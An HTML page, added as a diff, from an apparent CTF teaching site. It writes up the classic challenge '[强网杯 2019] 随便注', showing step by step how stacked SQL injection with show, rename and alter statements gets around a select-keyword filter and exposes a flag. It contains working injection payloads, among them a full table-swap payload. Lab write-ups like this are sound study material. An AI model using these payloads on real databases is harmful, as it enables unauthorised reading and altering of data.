@@ -1,0 +1,80 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <meta name="robots" content="noindex">
+  <title>随便注：堆叠注入绕过过滤（公开经典题） · 题解区</title>
+  <meta name="description" content="[强网杯 2019] 随便注 复盘：堆叠注入与 rename/alter 绕过 select 过滤。">
+  <meta name="theme-color" content="#05070d">
+  <link rel="icon" href="../favicon.svg" type="image/svg+xml">
+  <link rel="stylesheet" href="../styles.css">
+</head>
+<body class="sub">
+  <header class="nav">
+    <div class="wrap nav-inner">
+      <a class="brand" href="../">
+        <span class="brand-mark" aria-hidden="true"><i></i><i></i><i></i></span>
+        <span class="brand-text">
+          <small>CTF LAB</small>
+          <strong>实训导航</strong>
+        </span>
+      </a>
+      <nav class="nav-links">
+        <a href="./">返回题目列表</a>
+        <a href="../">返回主站</a>
+      </nav>
+    </div>
+  </header>
+
+  <main>
+    <article class="doc">
+      <p class="card-tag tag-magenta">SQL 注入 · 公开经典题</p>
+      <h1>[强网杯 2019] 随便注</h1>
+      <p class="doc-meta">考点：堆叠注入 + 绕过 select 过滤 · 对应第 9 讲 注入 · 平台：BUUCTF / CTF²</p>
+
+      <h2>题目背景</h2>
+      <p>输入数字查询一张表。名字叫「随便注」，实际上是堆叠注入的名场面：union 被过滤，但分号还在，可以在一条请求里执行第二条 SQL。</p>
+
+      <h2>考点分析</h2>
+      <p>堆叠注入：MySQL 多语句执行开启时，用 <code>;</code> 分隔追加 <code>show</code>、<code>rename</code>、<code>alter</code> 这些不被过滤的语句。select 类关键字被正则拦截，不能 union，那就把 flag 表「搬到」默认查询能查到的地方。对应第 9 讲「注入」。</p>
+
+      <h2>复现步骤</h2>
+      <ol>
+        <li>输入 <code>1'</code> 报错——字符型注入点确认。</li>
+        <li>尝试 <code>1' or 1=1#</code>，发现 select 相关关键字被正则过滤，union 用不了。</li>
+        <li>堆叠查结构：<code>1';show databases#</code> → <code>1';show tables#</code>，看到两个表：<code>words</code> 和纯数字表 <code>1919810931114514</code>（纯数字表名要用反引号包住）。</li>
+        <li><code>1';show columns from `1919810931114514`#</code>——里面只有一列 flag。默认查询走的是 words 表，那就把两张表换名。</li>
+        <li>执行换表 payload（见折叠块），再用 <code>1' or 1=1#</code> 让默认查询把新的 words 表整表查出。</li>
+      </ol>
+      <details>
+        <summary>换表 Payload（点开查看）</summary>
+        <pre>1';rename table words to words2;rename table `1919810931114514` to words;alter table words change flag id varchar(100);#</pre>
+        <p>words 让位成 words2，flag 表顶替成 words，flag 列改名为 id（对齐默认查询的列名）。随后 <code>1' or 1=1#</code> 输出的「id」列就是原 flag 列。</p>
+      </details>
+      <details>
+        <summary>Flag（点开显示）</summary>
+        <p>页面回显中形如 <code>flag{...}</code>，以实际环境为准。</p>
+      </details>
+
+      <h2>复盘与追问</h2>
+      <p>课堂会追问：<code>show</code> 为什么能顶替 select 的侦察工作？rename/alter 属于 DDL，为什么通常不在过滤名单里？这道题还有预处理语句等其他绕法吗（进阶）？</p>
+      <p class="doc-back"><a href="./">← 返回题目列表</a></p>
+    </article>
+  </main>
+
+  <footer class="footer">
+    <div class="wrap footer-inner">
+      <div>
+        <strong>题解区</strong>
+        <p>收录公开经典题的教学整理。教程以 Hello-CTF 为准，题目以 CTF² 为准。</p>
+      </div>
+      <ul>
+        <li><a href="../">返回主站</a></li>
+        <li><a class="ext" href="https://hello-ctf.com/" target="_blank" rel="noopener noreferrer">Hello-CTF</a></li>
+        <li><a class="ext" href="https://ctf2.dasctf.com/" target="_blank" rel="noopener noreferrer">CTF²</a></li>
+      </ul>
+    </div>
+  </footer>
+</body>
+</html>
